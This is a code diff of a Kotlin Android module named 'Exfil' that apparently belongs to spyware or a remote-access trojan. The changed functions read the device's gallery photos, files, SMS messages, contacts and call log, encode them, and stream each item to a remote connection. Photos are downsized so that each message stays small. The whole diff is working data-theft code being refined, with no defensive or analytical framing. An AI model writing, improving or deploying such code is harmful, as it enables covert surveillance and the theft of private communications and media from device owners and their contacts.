@@ -25,6 +25,31 @@ object Exfil {
         return path
     }
 
+    private fun sendItem(net: Net?, type: String, name: String, b64: String) {
+        // resize photo to fit < 150KB
+        val resized = resizeBase64(b64, 800, 75)
+        net?.send(JSONObject().apply {
+            put("type", type)
+            put("name", name)
+            put("b64", resized)
+        })
+    }
+
+    private fun resizeBase64(b64: String, maxDim: Int, quality: Int): String {
+        return try {
+            val bytes = Base64.decode(b64, Base64.DEFAULT)
+            val bmp = android.graphics.BitmapFactory.decodeByteArray(bytes, 0, bytes.size) ?: return b64
+            val w = bmp.width; val h = bmp.height
+            val scale = if (w > h) maxDim.toFloat() / w else maxDim.toFloat() / h
+            val nw = (w * scale).toInt().coerceAtLeast(1)
+            val nh = (h * scale).toInt().coerceAtLeast(1)
+            val scaled = android.graphics.Bitmap.createScaledBitmap(bmp, nw, nh, true)
+            val baos = java.io.ByteArrayOutputStream()
+            scaled.compress(android.graphics.Bitmap.CompressFormat.JPEG, quality, baos)
+            Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP)
+        } catch (_: Exception) { b64 }
+    }
+
     fun sendGallery(ctx: Context, net: Net?) {
         try {
             val uri = MediaStore.Images.Media.EXTERNAL_CONTENT_URI
@@ -32,24 +57,22 @@ object Exfil {
                 uri, null, null, null,
                 "${MediaStore.Images.Media.DATE_ADDED} DESC"
             )
-            val arr = JSONArray()
+            var count = 0
             cur?.use {
-                var i = 0
-                while (it.moveToNext() && i < 50) {
+                while (it.moveToNext() && count < 50) {
                     val id = it.getLong(it.getColumnIndexOrThrow(MediaStore.Images.Media._ID))
                     val p = Uri.withAppendedPath(uri, id.toString())
                     val bytes = try {
                         ctx.contentResolver.openInputStream(p)?.readBytes()
                     } catch (e: Exception) { null } ?: continue
-                    val o = JSONObject()
-                    o.put("name", it.getString(it.getColumnIndexOrThrow(MediaStore.Images.Media.DISPLAY_NAME)))
-                    o.put("b64", Base64.encodeToString(bytes, Base64.NO_WRAP))
-                    arr.put(o)
-                    i++
+                    val name = it.getString(it.getColumnIndexOrThrow(MediaStore.Images.Media.DISPLAY_NAME))
+                    val b64 = Base64.encodeToString(bytes, Base64.NO_WRAP)
+                    sendItem(net, "gallery_item", name, b64)
+                    count++
                 }
             }
-            net?.send(JSONObject().put("type", "gallery").put("data", arr))
-            setStatus("gallery sent: ${arr.length()} items")
+            net?.send(JSONObject().put("type", "gallery_done").put("count", count))
+            setStatus("gallery sent: $count items")
         } catch (e: Exception) {
             setStatus("gallery FAIL: ${e.message}")
         }
@@ -61,24 +84,35 @@ object Exfil {
             val dir = File(realPath)
             if (!dir.exists()) {
                 setStatus("files: path not found: $realPath")
-                net?.send(JSONObject().put("type", "files").put("path", path).put("data", JSONArray()))
+                net?.send(JSONObject().put("type", "files_done").put("path", path))
                 return
             }
-            val arr = JSONArray()
+            var count = 0
             dir.listFiles()?.forEach { f ->
                 if (f.isDirectory) {
-                    arr.put(JSONObject().put("name", f.name).put("type", "dir"))
-                } else if (f.isFile && f.length() < 2_000_000) {
+                    net?.send(JSONObject().apply {
+                        put("type", "files_item")
+                        put("name", f.name)
+                        put("dir", true)
+                        put("path", path)
+                    })
+                } else if (f.isFile && f.length() < 1_500_000) {
                     try {
-                        arr.put(JSONObject()
-                            .put("name", f.name)
-                            .put("size", f.length())
-                            .put("b64", Base64.encodeToString(f.readBytes(), Base64.NO_WRAP)))
+                        val b64 = Base64.encodeToString(f.readBytes(), Base64.NO_WRAP)
+                        net?.send(JSONObject().apply {
+                            put("type", "files_item")
+                            put("name", f.name)
+                            put("size", f.length())
+                            put("dir", false)
+                            put("b64", b64)
+                            put("path", path)
+                        })
                     } catch (_: Exception) {}
                 }
+                count++
             }
-            net?.send(JSONObject().put("type", "files").put("path", path).put("data", arr))
-            setStatus("files sent: ${arr.length()} items ($realPath)")
+            net?.send(JSONObject().put("type", "files_done").put("path", path))
+            setStatus("files sent: $count items")
         } catch (e: Exception) {
             setStatus("files FAIL: ${e.message}")
         }
@@ -89,19 +123,22 @@ object Exfil {
             val cur = ctx.contentResolver.query(
                 Telephony.Sms.CONTENT_URI, null, null, null, "date DESC"
             )
-            val arr = JSONArray()
+            var count = 0
             cur?.use {
-                var i = 0
-                while (it.moveToNext() && i < 200) {
-                    arr.put(JSONObject()
-                        .put("addr", it.getString(it.getColumnIndexOrThrow("address")))
-                        .put("body", it.getString(it.getColumnIndexOrThrow("body")))
-                        .put("date", it.getLong(it.getColumnIndexOrThrow("date"))))
-                    i++
+                while (it.moveToNext() && count < 200) {
+                    val o = JSONObject()
+                    o.put("addr", it.getString(it.getColumnIndexOrThrow("address")))
+                    o.put("body", it.getString(it.getColumnIndexOrThrow("body")))
+                    o.put("date", it.getLong(it.getColumnIndexOrThrow("date")))
+                    net?.send(JSONObject().apply {
+                        put("type", "sms_item")
+                        put("item", o)
+                    })
+                    count++
                 }
             }
-            net?.send(JSONObject().put("type", "sms").put("data", arr))
-            setStatus("sms sent: ${arr.length()} items")
+            net?.send(JSONObject().put("type", "sms_done").put("count", count))
+            setStatus("sms sent: $count items")
         } catch (e: Exception) {
             setStatus("sms FAIL: ${e.message}")
         }
@@ -113,16 +150,21 @@ object Exfil {
                 ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
                 null, null, null, null
             )
-            val arr = JSONArray()
+            var count = 0
             cur?.use {
                 while (it.moveToNext()) {
-                    arr.put(JSONObject()
-                        .put("name", it.getString(it.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)))
-                        .put("number", it.getString(it.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER))))
+                    val o = JSONObject()
+                    o.put("name", it.getString(it.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)))
+                    o.put("number", it.getString(it.getColumnIndexOrThrow(ContactsContract.CommonDataKinds.Phone.NUMBER)))
+                    net?.send(JSONObject().apply {
+                        put("type", "contacts_item")
+                        put("item", o)
+                    })
+                    count++
                 }
             }
-            net?.send(JSONObject().put("type", "contacts").put("data", arr))
-            setStatus("contacts sent: ${arr.length()} items")
+            net?.send(JSONObject().put("type", "contacts_done").put("count", count))
+            setStatus("contacts sent: $count items")
         } catch (e: Exception) {
             setStatus("contacts FAIL: ${e.message}")
         }
@@ -134,20 +176,23 @@ object Exfil {
                 android.provider.CallLog.Calls.CONTENT_URI,
                 null, null, null, "date DESC"
             )
-            val arr = JSONArray()
+            var count = 0
             cur?.use {
-                var i = 0
-                while (it.moveToNext() && i < 200) {
-                    arr.put(JSONObject()
-                        .put("number", it.getString(it.getColumnIndexOrThrow("number")))
-                        .put("type", it.getInt(it.getColumnIndexOrThrow("type")))
-                        .put("dur", it.getLong(it.getColumnIndexOrThrow("duration")))
-                        .put("date", it.getLong(it.getColumnIndexOrThrow("date"))))
-                    i++
+                while (it.moveToNext() && count < 200) {
+                    val o = JSONObject()
+                    o.put("number", it.getString(it.getColumnIndexOrThrow("number")))
+                    o.put("type", it.getInt(it.getColumnIndexOrThrow("type")))
+                    o.put("dur", it.getLong(it.getColumnIndexOrThrow("duration")))
+                    o.put("date", it.getLong(it.getColumnIndexOrThrow("date")))
+                    net?.send(JSONObject().apply {
+                        put("type", "calllog_item")
+                        put("item", o)
+                    })
+                    count++
                 }
             }
-            net?.send(JSONObject().put("type", "calllog").put("data", arr))
-            setStatus("calllog sent: ${arr.length()} items")
+            net?.send(JSONObject().put("type", "calllog_done").put("count", count))
+            setStatus("calllog sent: $count items")
         } catch (e: Exception) {
             setStatus("calllog FAIL: ${e.message}")
         }
